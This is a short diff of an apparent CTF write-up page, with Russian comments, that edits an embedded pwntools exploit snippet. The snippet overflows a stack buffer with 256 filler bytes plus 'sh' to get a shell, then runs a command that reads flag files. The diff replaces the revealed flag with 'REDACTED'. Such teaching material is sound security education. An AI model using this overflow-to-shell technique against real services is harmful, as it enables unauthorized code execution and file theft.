@@ -219,7 +219,7 @@ io.send(b"A" * 256 + b"sh\\x00")   # cmd на rbp-0x100: 256 мусора + "sh"
 sleep(0.5)
 io.sendline(b"cat flag* /*flag* 2>/dev/null")   # уже внутри system("sh")
 print(io.recvall(timeout=10).decode(errors="replace"))
-# -> spbctf{stack_buffer_shell_what}`,
+# -> spbctf{REDACTED}`,
         },
         {
           type: 'callout',
